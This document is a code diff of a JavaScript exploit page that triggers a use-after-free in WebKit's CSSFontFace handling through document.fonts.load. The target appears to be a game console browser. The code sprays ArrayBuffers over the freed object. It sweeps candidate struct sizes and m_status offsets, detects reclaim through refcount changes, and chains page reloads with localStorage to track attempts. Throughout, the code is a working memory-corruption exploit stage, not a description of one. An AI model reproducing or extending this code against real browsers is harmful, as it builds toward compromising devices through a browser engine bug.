@@ -6,21 +6,15 @@
    with ArrayBuffers sized to CSSFontFace, and the struct the engine keeps
    reading is now attacker bytes.
 
-   The exploit path needs five numbers to continue:
-     wk_CSSFontFace_sizeof
-     wk_CSSFontFace_m_status
-     wk_CSSFontFace_m_featureSettings_m_buffer
-     wk_CSSFontFace_m_featureSettings_m_size
-     wk_CSSFontFace_m_featureSettings_m_capacity
+   The read primitive needs five numbers. Four are struct offsets that have not
+   moved since 6.00. Two are near the edge: sizeof (0xb8 from 9.00) and m_status
+   (0x7a from 10.00). This page measures both on the console, with no kernel
+   read and no constants table.
 
-   This page measures the first two on the console itself, with no kernel read
-   and no constants table: sweep the ArrayBuffer size, and look for the sprayed
-   buffer whose refcount moved from 1 to 2 when the engine touched the freed
-   slot. The refcount bump is status-independent, so the size can be pinned
-   before the status byte is known.
-
-   If the sweep finds nothing, the bug does not fire on this WebKit build and
-   the hunt moves to a different primitive. Either answer is worth having. */
+   Memory note: a failed attempt leaves document.fonts.load unsettled, and the
+   promise retains the FontFaceSet and the rules it walked. That cannot be
+   cancelled from script. One attempt per document, then navigate -- the
+   document teardown is the only reliable reset on this browser. */
 (function () {
   "use strict";
 
@@ -68,6 +62,7 @@
   }
 
   var Q = new URLSearchParams(location.search);
+
   function hexArg(name, fallback) {
     var v = Q.get(name);
     if (v === null) return fallback;
@@ -75,19 +70,73 @@
     return isNaN(n) ? fallback : n;
   }
 
-  var SPRAY_COUNT = 0xb0;
-  var SPRAY_RULE =
-    "@font-face { font-family: spray; src: local(Helvetica Bold); unicode-range: U+0043; }";
+  function intArg(name, fallback) {
+    var v = Q.get(name);
+    if (v === null) return fallback;
+    var n = parseInt(v, 10);
+    return isNaN(n) ? fallback : n;
+  }
+
+  var SPRAY_COUNT = intArg("spray", 0xb0);
   var UAF_RULE =
     "@font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; }";
 
-  var SIZES = [0xb8, 0xc0, 0xa8, 0xb0, 0xc8, 0xd0, 0xe0, 0x120, 0x128];
-  var STATUSES = [0x7a, 0x78, 0x80, 0x70, 0x120];
+  var DEFAULT_SIZES = [0xb8, 0xc0, 0xa8, 0xb0, 0xc8, 0xd0, 0xe0, 0x120, 0x128];
+  var STATUSES = [0x7a, 0x78, 0x80, 0x70, 0x60, 0xa8, 0x120];
   var FAMILIES = ["Helvetica", "Arial", "Sans Serif", "sans-serif", "Times New Roman"];
 
+  var STORE_RUNS = "uaf1404-runs";
+  var STORE_NEXT = "uaf1404-next";
+
+  function readRuns() {
+    try {
+      var raw = localStorage.getItem(STORE_RUNS);
+      return raw ? JSON.parse(raw) : {};
+    } catch (e) {
+      return {};
+    }
+  }
+
+  function writeRuns(map) {
+    try {
+      localStorage.setItem(STORE_RUNS, JSON.stringify(map));
+    } catch (e) { /* quota or blocked */ }
+  }
+
+  function saveRun(report) {
+    var map = readRuns();
+    var key = "0x" + report.sizeOf.toString(16);
+    map[key] = report;
+    writeRuns(map);
+  }
+
+  function stage0() {
+    var caps = [];
+    caps.push(["FontFace", typeof FontFace]);
+    caps.push(["document.fonts", typeof document.fonts]);
+    caps.push(["fonts.load", document.fonts && typeof document.fonts.load]);
+    caps.push(["fonts.clear", document.fonts && typeof document.fonts.clear]);
+    caps.push(["Uint8Array", typeof Uint8Array]);
+    caps.push(["localStorage", typeof localStorage]);
+    caps.push(["BigInt", typeof BigInt]);
+
+    try {
+      var s = document.createElement("style");
+      document.head.appendChild(s);
+      s.sheet.insertRule("@font-face { font-family: p; src: local(Arial); }", 0);
+      caps.push(["insertRule", "ok, cssRules=" + s.sheet.cssRules.length]);
+      caps.push(["cssText", String(s.sheet.cssRules[0].cssText.indexOf("font-face") !== -1)]);
+      s.sheet.deleteRule(0);
+      document.head.removeChild(s);
+    } catch (e) {
+      caps.push(["insertRule", "threw: " + e.message]);
+    }
+
+    return caps;
+  }
+
   /* A must resolve, or the thenable getter never fires and nothing is freed.
-     The reference rule uses local(Helvetica), which does not exist on a PS4.
-     Ask the engine which families it can actually resolve before trusting it. */
+     The reference rule uses local(Helvetica). Ask the engine first. */
   async function probeFamily(family, timeoutMs) {
     var ff = null;
     try {
@@ -106,44 +155,6 @@
     }
   }
 
-  function stage0() {
-    var caps = [];
-    caps.push(["FontFace", typeof FontFace]);
-    caps.push(["document.fonts", typeof document.fonts]);
-    caps.push(["fonts.load", document.fonts && typeof document.fonts.load]);
-    caps.push(["fonts.add", document.fonts && typeof document.fonts.add]);
-    caps.push(["fonts.delete", document.fonts && typeof document.fonts.delete]);
-    caps.push(["Uint8Array", typeof Uint8Array]);
-    caps.push(["URLSearchParams", typeof URLSearchParams]);
-    caps.push(["BigInt", typeof BigInt]);
-
-    try {
-      var s = document.createElement("style");
-      document.head.appendChild(s);
-      s.sheet.insertRule(SPRAY_RULE, 0);
-      s.sheet.insertRule(UAF_RULE, 1);
-      caps.push(["insertRule", "ok, cssRules=" + s.sheet.cssRules.length]);
-      var text = s.sheet.cssRules[1].cssText;
-      caps.push(["cssText readable", String(text.indexOf("unicode-range") !== -1)]);
-      s.sheet.deleteRule(1);
-      s.sheet.deleteRule(0);
-      document.head.removeChild(s);
-    } catch (e) {
-      caps.push(["insertRule", "threw: " + e.message]);
-    }
-
-    try {
-      var probe = new FontFace("probe", "local(Helvetica)", { unicodeRange: "U+0041" });
-      caps.push(["FontFace ctor", "ok, unicodeRange=" + probe.unicodeRange]);
-      document.fonts.add(probe);
-      document.fonts.delete(probe);
-    } catch (e) {
-      caps.push(["FontFace ctor", "threw: " + e.message]);
-    }
-
-    return caps;
-  }
-
   async function attempt(sizeOf, statusOff, timeoutMs, family) {
     var t0 = Date.now();
     var abs = new Array(SPRAY_COUNT);
@@ -154,7 +165,6 @@
     var fam = family || "Helvetica";
     var sprayRule = "@font-face { font-family: spray; src: local(" + fam +
       " Bold); unicode-range: U+0043; }";
-    var uafRule = UAF_RULE;
 
     var hadThen = Object.prototype.hasOwnProperty.call(FontFace.prototype, "then");
     var oldThen = hadThen ? Object.getOwnPropertyDescriptor(FontFace.prototype, "then") : null;
@@ -172,7 +182,7 @@
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
       var uafIndex = style.sheet.cssRules.length;
-      style.sheet.insertRule(uafRule, style.sheet.cssRules.length);
+      style.sheet.insertRule(UAF_RULE, style.sheet.cssRules.length);
       for (i = SPRAY_COUNT / 4; i < SPRAY_COUNT; i++) {
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
@@ -214,16 +224,17 @@
 
       var loaded = await withTimeout(document.fonts.load("1em a, b", "AB"), timeoutMs, "fonts.load");
 
-      Object.defineProperty(FontFace.prototype, "then",
-        hadThen ? oldThen : { configurable: true, value: undefined });
-      if (!hadThen) {
-        try { delete FontFace.prototype.then; } catch (e) { /* non-configurable on this build */ }
+      if (hadThen) {
+        try { Object.defineProperty(FontFace.prototype, "then", oldThen); } catch (e) { /* ignore */ }
+      } else {
+        try { delete FontFace.prototype.then; } catch (e) { /* non-configurable */ }
       }
 
       var fonts = loaded.ok ? loaded.value : null;
       var report = {
         sizeOf: sizeOf,
         statusOff: statusOff,
+        spray: SPRAY_COUNT,
         fired: fired,
         firedError: firedError,
         timedOut: !!loaded.timedOut,
@@ -236,9 +247,8 @@
 
       if (fonts) {
         for (var fi = 0; fi < fonts.length; fi++) {
-          var f = fonts[fi];
           var ur = null;
-          try { ur = f.unicodeRange; } catch (e) { ur = "<threw>"; }
+          try { ur = fonts[fi].unicodeRange; } catch (e) { ur = "<threw>"; }
           report.unicodeRanges.push(String(ur));
         }
       }
@@ -253,80 +263,27 @@
       }
 
       if (fonts) {
-        try { fonts.length = 0; } catch (e) { /* frozen array on some builds */ }
+        try { fonts.length = 0; } catch (e) { /* frozen on some builds */ }
       }
 
       return report;
     } finally {
       if (A) {
-        try { document.fonts.delete(A); } catch (e) { /* already gone */ }
+        try { document.fonts.delete(A); } catch (e) { /* gone */ }
       }
       if (style && style.parentNode) {
         style.parentNode.removeChild(style);
       }
       abs.length = 0;
-      if (Object.prototype.hasOwnProperty.call(FontFace.prototype, "then")) {
-        if (hadThen) {
-          try { Object.defineProperty(FontFace.prototype, "then", oldThen); } catch (e) { /* ignore */ }
-        } else {
-          try { delete FontFace.prototype.then; } catch (e) { /* ignore */ }
-        }
+      if (document.fonts && typeof document.fonts.clear === "function") {
+        try { document.fonts.clear(); } catch (e) { /* not supported */ }
       }
     }
   }
 
-  function fmt(report) {
-    var s = "sizeof=0x" + report.sizeOf.toString(16) +
-      " status=0x" + report.statusOff.toString(16) +
-      " | fired=" + report.fired +
-      " fonts=" + report.fontCount;
-    if (report.timedOut) s += " TIMEOUT";
-    if (report.loadError) s += " ERR:" + report.loadError;
-    if (report.firedError) s += " SPRAYERR:" + report.firedError;
-    if (report.unicodeRanges.length) s += " ur=[" + report.unicodeRanges.join(",") + "]";
-    if (report.reclaimed.length) {
-      s += " RECLAIM=[" + report.reclaimed.map(function (r) {
-        return "#" + r.index + ":rc" + r.refcount;
-      }).join(" ") + "]";
-    }
-    s += " " + report.ms + "ms";
-    return s;
-  }
-
-  function verdict(report) {
-    if (!report.fired) return "the thenable getter never fired -- A did not resolve";
-    if (report.reclaimed.length === 0) return "nothing reclaimed the freed slot at this size";
-    var foundFont = report.unicodeRanges.some(function (u) { return u === "U+0-10FFFF"; });
-    if (!foundFont) return "reclaim happened but no default-unicodeRange FontFace -- m_status is wrong";
-    return "UAF ACHIEVED -- sizeof and m_status both confirmed";
-  }
-
-  var ALL = [];
-
-  function persist(tag) {
-    try {
-      localStorage.setItem("uaf1404", JSON.stringify({
-        when: new Date().toISOString(),
-        ua: navigator.userAgent,
-        tag: tag || "partial",
-        runs: ALL
-      }));
-    } catch (e) { /* storage full or blocked */ }
-  }
-
-  function makeSizes() {
-    if (Q.get("wide") !== "1") return SIZES.slice();
-    var from = hexArg("from", 0x80);
-    var to = hexArg("to", 0x180);
-    var step = hexArg("step", 8);
-    var out = [];
-    for (var s = from; s <= to; s += step) out.push(s);
-    return out;
-  }
-
   function oneLine(r) {
-    var s = "  sizeof=0x" + r.sizeOf.toString(16) + " fired=" + r.fired +
-      " fonts=" + r.fontCount;
+    var s = "sizeof=0x" + r.sizeOf.toString(16) + " status=0x" + r.statusOff.toString(16) +
+      " fired=" + r.fired + " fonts=" + r.fontCount;
     if (r.timedOut) s += " TIMEOUT";
     if (r.loadError) s += " ERR";
     if (r.firedError) s += " SPRAYERR";
@@ -337,132 +294,243 @@
       }).join(" ") + "]";
     }
     if (r.unicodeRanges.length) s += " ur=[" + r.unicodeRanges.join(",") + "]";
+    s += " " + r.ms + "ms";
     return s;
   }
 
-  async function run() {
-    say("running", "run");
-    lines.length = 0;
-    ALL.length = 0;
-
-    log("=== stage 0: capabilities ===");
-    var caps = stage0();
-    for (var i = 0; i < caps.length; i++) {
-      log("  " + caps[i][0] + ": " + caps[i][1]);
+  function isWin(r) {
+    for (var i = 0; i < r.unicodeRanges.length; i++) {
+      if (r.unicodeRanges[i] === "U+0-10FFFF") {
+        return r.fontCount === 2;
+      }
     }
+    return false;
+  }
 
-    var sweep = Q.get("sweep") === "1";
-    var single = { size: hexArg("size", 0xb8), status: hexArg("status", 0x7a) };
-    var timeoutMs = parseInt(Q.get("timeout") || "3000", 10);
-    var sweepTimeout = parseInt(Q.get("stimeout") || "900", 10);
+  function makeSizes() {
+    if (Q.get("wide") !== "1") return DEFAULT_SIZES.slice();
+    var from = hexArg("from", 0x80);
+    var to = hexArg("to", 0x180);
+    var step = hexArg("step", 0x8);
+    var out = [];
+    for (var s = from; s <= to; s += step) out.push(s);
+    return out;
+  }
 
-    log("");
+  function urlFor(params) {
+    var parts = [];
+    for (var i = 0; i < params.length; i++) {
+      parts.push(params[i][0] + "=" + params[i][1]);
+    }
+    return location.pathname + "?" + parts.join("&");
+  }
+
+  function baseParams() {
+    var p = [["auto", "1"]];
+    if (Q.get("wide") === "1") {
+      p.push(["wide", "1"]);
+      p.push(["from", "0x" + hexArg("from", 0x80).toString(16)]);
+      p.push(["to", "0x" + hexArg("to", 0x180).toString(16)]);
+      p.push(["step", "0x" + hexArg("step", 0x8).toString(16)]);
+    }
+    if (Q.get("spray")) p.push(["spray", Q.get("spray")]);
+    if (Q.get("stimeout")) p.push(["stimeout", Q.get("stimeout")]);
+    return p;
+  }
+
+  var ALL = [];
+
+  async function resolveFamily(timeoutMs) {
     log("=== stage 0b: which local families resolve ===");
     var picked = null;
     var forced = Q.get("family");
     var probes = forced ? [forced] : FAMILIES;
-    for (var pi = 0; pi < probes.length; pi++) {
-      var pr = await probeFamily(probes[pi], Math.min(timeoutMs, 1500));
+    for (var i = 0; i < probes.length; i++) {
+      var pr = await probeFamily(probes[i], Math.min(timeoutMs, 1500));
       log("  " + pr.family + ": " +
         (pr.ok ? "resolves, " + pr.count + " face(s)" : "no (" + (pr.error || "0 faces") + ")"));
       if (pr.ok && picked === null) picked = pr.family;
     }
+    return picked;
+  }
+
+  async function runSingle() {
+    var size = hexArg("size", 0xb8);
+    var status = hexArg("status", 0x7a);
+    var timeoutMs = intArg("timeout", 3000);
+    var family = Q.get("family") || null;
+
+    var caps = stage0();
+    for (var i = 0; i < caps.length; i++) log("  " + caps[i][0] + ": " + caps[i][1]);
+    log("");
+
+    var picked = await resolveFamily(timeoutMs);
     if (picked === null) {
       log("  -> no local family resolved. A cannot load, the getter cannot fire.");
-      log("     try ?family=<name> with a family this build ships.");
       say("no local font", "bad");
       return;
     }
+    if (family) picked = family;
     log("  -> using " + picked);
-
-    var sizes = sweep ? makeSizes() : [single.size];
-
     log("");
-    log("=== stage 1: " + (sweep ? "size sweep, " + sizes.length + " sizes" : "single attempt") +
-      " (status=0x" + single.status.toString(16) + ") ===");
 
-    var t0 = Date.now();
-    var best = null;
+    var r = await attempt(size, status, timeoutMs, picked);
+    ALL.push(r);
+    saveRun(r);
+    log(oneLine(r));
+    log("");
 
-    for (var si = 0; si < sizes.length; si++) {
-      var r = await attempt(sizes[si], single.status, sweep ? sweepTimeout : timeoutMs, picked);
-      ALL.push(r);
-      log(oneLine(r));
-      persist("stage1");
-      if (r.reclaimed.length > 0 && best === null) {
-        best = r;
-        log("    ^ reclaim here");
-        if (!sweep) break;
-      }
-    }
-    log("  stage 1 took " + (Date.now() - t0) + "ms");
-
-    if (best === null) {
-      for (var bi2 = 0; bi2 < ALL.length; bi2++) {
-        if (ALL[bi2].reclaimed.length > 0) { best = ALL[bi2]; break; }
-      }
-    }
-
-    if (best === null) {
-      log("");
-      log("=== RESULT: no reclaim at any tried size ===");
-      log("    the free either did not happen or landed in a size class not covered.");
-      log("    next: ?auto=1&sweep=1&wide=1 to cover 0x80..0x180.");
+    if (isWin(r)) {
+      log("=== UAF ACHIEVED ===");
+      say("UAF ACHIEVED", "ok");
+    } else if (r.reclaimed.length > 0) {
+      log("=== reclaim at sizeof=0x" + r.sizeOf.toString(16) + ", status wrong ===");
+      say("size 0x" + r.sizeOf.toString(16) + ", status unknown", "run");
+    } else {
+      log("=== no reclaim at 0x" + r.sizeOf.toString(16) + " ===");
       say("no reclaim", "bad");
-      persist("done-noreclaim");
+    }
+  }
+
+  /* one attempt per document, then navigate. the document teardown is the
+     reset, because an unsettled fonts.load cannot be cancelled. */
+  async function runChain() {
+    var sizes = makeSizes();
+    var status = hexArg("status", 0x7a);
+    var timeoutMs = intArg("stimeout", 2000);
+    var totalMs = intArg("timeout", 2500);
+    var idx = intArg("i", 0);
+
+    try { localStorage.setItem(STORE_NEXT, String(idx)); } catch (e) { /* blocked */ }
+
+    if (idx >= sizes.length) {
+      finish();
       return;
     }
 
+    var caps = stage0();
+    var broken = false;
+    for (var i = 0; i < caps.length; i++) {
+      log("  " + caps[i][0] + ": " + caps[i][1]);
+      if (caps[i][0] === "insertRule" && String(caps[i][1]).indexOf("ok") !== 0) broken = true;
+    }
     log("");
-    log("=== RESULT: reclaim at sizeof=0x" + best.sizeOf.toString(16) + " ===");
+    log("=== chain " + (idx + 1) + "/" + sizes.length + " ===");
 
-    /* the size is pinned. now find the status byte that makes the load resolve. */
+    var picked = await resolveFamily(totalMs);
+    if (picked === null) {
+      log("  -> no local family resolved.");
+      say("no local font", "bad");
+      return;
+    }
+    log("  -> " + picked + " | testing sizeof=0x" + sizes[idx].toString(16));
     log("");
-    log("=== stage 2: status sweep at sizeof=0x" + best.sizeOf.toString(16) + " ===");
-    var win = null;
-    for (var ti = 0; ti < STATUSES.length; ti++) {
-      var r2 = await attempt(best.sizeOf, STATUSES[ti], Math.max(timeoutMs, 2500), picked);
-      ALL.push(r2);
-      log(oneLine(r2));
-      persist("stage2");
-      var hasDefault = false;
-      for (var ui = 0; ui < r2.unicodeRanges.length; ui++) {
-        if (r2.unicodeRanges[ui] === "U+0-10FFFF") hasDefault = true;
+
+    var r = await attempt(sizes[idx], status, timeoutMs, picked);
+    ALL.push(r);
+    saveRun(r);
+    log(oneLine(r));
+
+    var done = isWin(r) || r.reclaimed.length > 0;
+    if (done) {
+      try { localStorage.setItem(STORE_NEXT, "win"); } catch (e) { /* blocked */ }
+      log("");
+      if (isWin(r)) {
+        log("=== UAF ACHIEVED ON THIS BUILD ===");
+        log("  sizeof   = 0x" + r.sizeOf.toString(16));
+        log("  m_status = 0x" + r.statusOff.toString(16));
+        say("UAF ACHIEVED", "ok");
+      } else {
+        log("=== reclaim at sizeof=0x" + r.sizeOf.toString(16) + " ===");
+        log("  now sweep m_status at this size: ?size=0x" + r.sizeOf.toString(16) +
+          "&status=<candidate>&auto=1");
+        say("size 0x" + r.sizeOf.toString(16), "ok");
       }
-      if (r2.fontCount === 2 && hasDefault) {
-        win = r2;
-        log("    ^ both conditions met");
-        break;
-      }
+      return;
     }
 
-    if (win !== null) {
-      log("");
-      log("=== UAF ACHIEVED ON THIS BUILD ===");
-      log("  sizeof = 0x" + win.sizeOf.toString(16));
-      log("  m_status = 0x" + win.statusOff.toString(16));
-      log("  refcount offset 8, buffers reclaimed: " + win.reclaimed.length);
-      say("UAF ACHIEVED", "ok");
-      persist("done-uaf");
+    var nextParams = baseParams();
+    nextParams.push(["chain", "1"]);
+    nextParams.push(["i", String(idx + 1)]);
+    nextParams.push(["status", "0x" + status.toString(16)]);
+    if (!broken) {
+      log("  next in 400ms...");
+      setTimeout(function () {
+        location.replace(urlFor(nextParams));
+      }, 400);
     } else {
-      log("");
-      log("=== size pinned, status not found in the tried set ===");
-      log("    next: ?size=0x" + best.sizeOf.toString(16) + "&status=<candidate>");
-      say("size 0x" + best.sizeOf.toString(16) + ", status unknown", "run");
-      persist("done-partial");
-    }
-
-    if (resultsEl) {
-      resultsEl.textContent = ALL.map(oneLine).join("\n");
+      log("  stylesheet is not usable in this document, stopping.");
+      say("stylesheet broken", "bad");
     }
   }
 
-  window.uaf1404 = { run: run, attempt: attempt, stage0: stage0, dump: function () { return ALL; } };
+  function finish() {
+    var map = readRuns();
+    var sizes = makeSizes();
+    var rows = [];
+    var hit = null;
+    for (var i = 0; i < sizes.length; i++) {
+      var key = "0x" + sizes[i].toString(16);
+      if (!map[key]) {
+        rows.push(key + "  not tried");
+        continue;
+      }
+      rows.push(oneLine(map[key]));
+      if (map[key].reclaimed.length > 0) {
+        hit = map[key];
+      }
+    }
+    log("=== sweep finished ===");
+    for (var j = 0; j < rows.length; j++) log("  " + rows[j]);
+    if (resultsEl) resultsEl.textContent = rows.join("\n");
+    if (hit) {
+      say("reclaim at 0x" + hit.sizeOf.toString(16), "ok");
+    } else {
+      say("no reclaim anywhere", "bad");
+    }
+    try { localStorage.setItem(STORE_NEXT, "done"); } catch (e) { /* blocked */ }
+  }
 
-  if (Q.get("auto") === "1") {
-    run();
-  } else {
+  function boot() {
+    var mode = Q.get("mode");
+    var chain = Q.get("chain") === "1";
+
+    if (Q.get("report") === "1" || mode === "report") {
+      say("report", "");
+      finish();
+      return;
+    }
+
+    if (chain) {
+      say("chaining", "run");
+      runChain();
+      return;
+    }
+
+    if (Q.get("auto") === "1") {
+      say("running", "run");
+      if (mode === "chain") {
+        runChain();
+      } else {
+        runSingle();
+      }
+      return;
+    }
+
     say("idle", "");
-    log("press run, or load this page with ?auto=1");
+    log("press run for a single attempt, or use a link above.");
   }
+
+  window.uaf1404 = {
+    run: function () {
+      lines.length = 0;
+      say("running", "run");
+      runSingle();
+    },
+    attempt: attempt,
+    dump: function () { return ALL; },
+    runs: readRuns
+  };
+
+  boot();
 })();
